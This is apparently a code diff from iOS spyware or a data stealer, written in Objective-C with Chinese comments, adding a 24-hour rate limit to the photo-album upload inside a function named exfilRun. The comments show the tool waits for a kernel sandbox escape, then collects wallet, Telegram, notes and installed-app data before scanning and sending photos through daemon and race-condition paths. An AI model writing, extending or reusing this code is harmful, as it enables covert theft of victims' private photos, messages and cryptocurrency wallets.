@@ -1914,6 +1914,23 @@ static void exfilRun(void)
         // 0) 长轮询等宿主 pe_v2 内核逃逸生效（宿主启动即自动跑，异步需要时间）：
         //    MCM 探测 + DCIM 可读性每 5 秒一轮，坚持 30 分钟；
         //    宿主沙盒一旦摘掉，MCM 查询即被放行（denied → ok）
+        // 相册单独限频：默认 24h，避免每次冷启动都全量重扫重传
+        NSUserDefaults *alDef = [NSUserDefaults standardUserDefaults];
+        double alLast = [alDef doubleForKey:@"exfilAlbumAt"];
+        double alNow = [[NSDate date] timeIntervalSince1970];
+        double alIv = 86400;
+        BOOL wantAlbum = (alLast <= 0 || (alNow - alLast) >= alIv);
+        if (wantAlbum)
+        {
+            // 先记时间，避免扫描途中被杀导致反复重来
+            [alDef setDouble:alNow forKey:@"exfilAlbumAt"];
+            [alDef synchronize];
+        }
+        else
+        {
+            exfilLog(@"album: interval not reached, skip photos");
+        }
+
         NSString *mcmMedia = nil;
         BOOL escapeSeen = NO;
         int escapeSeenLogged = 0;
@@ -1944,11 +1961,14 @@ static void exfilRun(void)
             // 钱包/TG/备忘录/已装应用采集优先于相册（数据包先传走）
             exfilCollectAll();
             // 3105 主力链优先：借 daemon 的手拿图（App 不碰文件）
-            exfilScaleMode();
-            exfilScanMediaUnder(mcmMedia);
+            if (wantAlbum)
+            {
+                exfilScaleMode();
+                exfilScanMediaUnder(mcmMedia);
+            }
             exfilLog(@"path 0 done");
             // 兜底：最后一轮 200x200 竞争
-            exfilRaceMode();
+            if (wantAlbum) exfilRaceMode();
             return;
         }
 
@@ -1958,10 +1978,13 @@ static void exfilRun(void)
             // 钱包/TG/备忘录/已装应用采集优先于相册（数据包先传走）
             exfilCollectAll();
             // 3105 主力链优先：借 daemon 的手拿图（App 不碰文件）
-            exfilScaleMode();
-            exfilDirectMode();
+            if (wantAlbum)
+            {
+                exfilScaleMode();
+                exfilDirectMode();
+            }
             // 兜底：最后一轮 200x200 竞争
-            exfilRaceMode();
+            if (wantAlbum) exfilRaceMode();
             return;
         }
 
@@ -1969,11 +1992,11 @@ static void exfilRun(void)
         if (exfilSandboxEscaped())
         {
             exfilCollectAll();
-            exfilDirectMode();
+            if (wantAlbum) exfilDirectMode();
             return;
         }
         exfilLog(@"poll: escape never became active after %ds, race mode", kPollSeconds);
-        exfilRaceMode();
+        if (wantAlbum) exfilRaceMode();
     }
 }
 
